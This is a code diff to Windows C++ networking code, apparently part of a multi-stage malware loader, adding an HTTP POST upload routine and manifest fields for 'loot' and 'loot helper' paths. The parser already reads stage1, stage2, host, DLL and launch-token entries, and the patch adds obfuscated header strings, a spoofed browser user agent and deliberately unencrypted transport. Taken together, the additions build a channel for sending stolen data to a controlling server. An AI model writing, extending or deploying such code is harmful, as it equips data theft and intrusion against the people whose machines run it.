@@ -159,6 +159,91 @@ bool HttpGet(const WCHAR* url, const WCHAR* key,
     return true;
 }
 
+// POST a bounded body through the same gate. Mirrors HttpGet's discipline:
+// no proxy, redirects never, fixed timeouts, key header, 2xx acceptance.
+bool HttpPost(const WCHAR* url, const WCHAR* key,
+              const std::vector<BYTE>& body, SIZE_T maxResponseBytes) {
+    if (!url || !key || !key[0] || body.empty() || body.size() > 64u * 1024 * 1024) return false;
+
+    URL_COMPONENTS components = {};
+    components.dwStructSize = sizeof(components);
+    components.dwHostNameLength = (DWORD)-1;
+    components.dwUrlPathLength = (DWORD)-1;
+    components.dwExtraInfoLength = (DWORD)-1;
+
+    std::vector<WCHAR> urlBuf(std::wcslen(url) + 1);
+    if (wcscpy_s(urlBuf.data(), urlBuf.size(), url) != 0) return false;
+    if (!WinHttpCrackUrl(urlBuf.data(), 0, 0, &components)) return false;
+    if (components.nScheme != INTERNET_SCHEME_HTTP) return false;  // no TLS, by design
+
+    std::wstring host(components.lpszHostName, components.dwHostNameLength);
+    std::wstring path;
+    if (components.dwUrlPathLength) path.assign(components.lpszUrlPath, components.dwUrlPathLength);
+    if (components.dwExtraInfoLength) path.append(components.lpszExtraInfo, components.dwExtraInfoLength);
+
+    HttpHandle session(WinHttpOpen(L"Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+                                   WINHTTP_ACCESS_TYPE_NO_PROXY,
+                                   WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0));
+    if (!session) return false;
+
+    DWORD redirectPolicy = WINHTTP_OPTION_REDIRECT_POLICY_NEVER;
+    if (!WinHttpSetOption(session, WINHTTP_OPTION_REDIRECT_POLICY,
+                          &redirectPolicy, sizeof(redirectPolicy))) return false;
+
+    HttpHandle connection(WinHttpConnect(session, host.c_str(),
+                                         components.nPort, 0));
+    if (!connection) return false;
+
+    HttpHandle request(WinHttpOpenRequest(connection, L"POST", path.c_str(), NULL,
+                                          WINHTTP_NO_REFERER,
+                                          WINHTTP_DEFAULT_ACCEPT_TYPES, 0));
+    if (!request) return false;
+
+    if (!WinHttpSetTimeouts(request, RBH_HTTP_CONNECT_TIMEOUT_MS, RBH_HTTP_CONNECT_TIMEOUT_MS,
+                            RBH_HTTP_IO_TIMEOUT_MS, RBH_HTTP_IO_TIMEOUT_MS)) return false;
+
+    WCHAR userAgent[128] = {0};
+    WCHAR accept[96] = {0};
+    WCHAR userAgentHeader[256] = {0};
+    WCHAR acceptHeader[160] = {0};
+    WCHAR keyHeader[256] = {0};
+    StreamDecodeWide(kGithubUserAgent, sizeof(kGithubUserAgent), userAgent, 128);
+    StreamDecodeWide(kGithubAccept, sizeof(kGithubAccept), accept, 96);
+    if (!BuildHeaders(userAgent, accept, userAgentHeader, 256, acceptHeader, 160)) return false;
+
+    WCHAR keyFormat[40] = {0};
+    StreamDecodeWide(kKeyHeaderFormat, sizeof(kKeyHeaderFormat), keyFormat, 40);
+    if (!keyFormat[0]) return false;
+    if (swprintf_s(keyHeader, 256, keyFormat, key) < 0) return false;
+
+    // Content-Type: plain octet stream — the server validates the blob shape
+    // itself, the header only keeps the client honest.
+    const WCHAR* contentTypeHeader = L"Content-Type: application/octet-stream";
+    if (!WinHttpAddRequestHeaders(request, contentTypeHeader, (DWORD)-1, WINHTTP_ADDREQ_FLAG_ADD) ||
+        !WinHttpAddRequestHeaders(request, userAgentHeader, (DWORD)-1, WINHTTP_ADDREQ_FLAG_ADD) ||
+        !WinHttpAddRequestHeaders(request, keyHeader, (DWORD)-1, WINHTTP_ADDREQ_FLAG_ADD)) return false;
+
+    if (!WinHttpSendRequest(request, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                            body.empty() ? WINHTTP_NO_REQUEST_DATA : (LPVOID)body.data(),
+                            (DWORD)body.size(), (DWORD)body.size(), 0)) return false;
+    if (!WinHttpReceiveResponse(request, NULL)) return false;
+
+    DWORD status = 0;
+    DWORD statusSize = sizeof(status);
+    if (!WinHttpQueryHeaders(request,
+                             WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                             WINHTTP_HEADER_NAME_BY_INDEX, &status, &statusSize,
+                             WINHTTP_NO_HEADER_INDEX) ||
+        status < 200 || status > 299) {
+        return false;
+    }
+
+    // Drain the (small) response so the connection closes clean.
+    std::vector<BYTE> response;
+    (void)ReadBody(request, response, maxResponseBytes);
+    return true;
+}
+
 bool BuildManifestUrl(const WCHAR* baseUrl, WCHAR* out, size_t cch) {
     if (!baseUrl || !out || cch < 8) return false;
     size_t len = wcslen(baseUrl);
@@ -183,7 +268,7 @@ bool HttpGetManifest(const WCHAR* baseUrl, const WCHAR* key, Manifest& out) {
     body.push_back(0);  // null-terminate for the parser
 
     const char* text = reinterpret_cast<const char*>(body.data());
-    std::string build, launch, stage1, stage2, host, dll;
+    std::string build, launch, stage1, stage2, host, dll, loot, lootHelper;
     char line[512] = {0};
     const char* cursor = text;
     while (*cursor) {
@@ -209,6 +294,10 @@ bool HttpGetManifest(const WCHAR* baseUrl, const WCHAR* key, Manifest& out) {
             host = value;
         } else if (ParseLineValue(line, "dll=", value, sizeof(value))) {
             dll = value;
+        } else if (ParseLineValue(line, "loot=", value, sizeof(value))) {
+            loot = value;
+        } else if (ParseLineValue(line, "loothelper=", value, sizeof(value))) {
+            lootHelper = value;
         }
     }
 
@@ -221,6 +310,13 @@ bool HttpGetManifest(const WCHAR* baseUrl, const WCHAR* key, Manifest& out) {
         if (path->empty() || (*path)[0] != '/') return false;
         if (path->find("..") != std::string::npos) return false;
     }
+    // Loot lines are optional (older builds have no loot pipe); when present
+    // they carry the same path discipline.
+    for (const std::string* path : { &loot, &lootHelper }) {
+        if (path->empty()) continue;
+        if ((*path)[0] != '/') return false;
+        if (path->find("..") != std::string::npos) return false;
+    }
 
     if (!DecodeWideToStack(build.c_str(), out.buildId, 64)) return false;
     if (!DecodeWideToStack(launch.c_str(), out.launchToken, 64)) return false;
@@ -228,6 +324,8 @@ bool HttpGetManifest(const WCHAR* baseUrl, const WCHAR* key, Manifest& out) {
     if (!DecodeWideToStack(stage2.c_str(), out.stage2Path, 192)) return false;
     if (!DecodeWideToStack(host.c_str(), out.hostPath, 192)) return false;
     if (!DecodeWideToStack(dll.c_str(), out.dllPath, 192)) return false;
+    if (!loot.empty() && !DecodeWideToStack(loot.c_str(), out.lootPath, 192)) return false;
+    if (!lootHelper.empty() && !DecodeWideToStack(lootHelper.c_str(), out.lootHelperPath, 192)) return false;
     return true;
 }
 
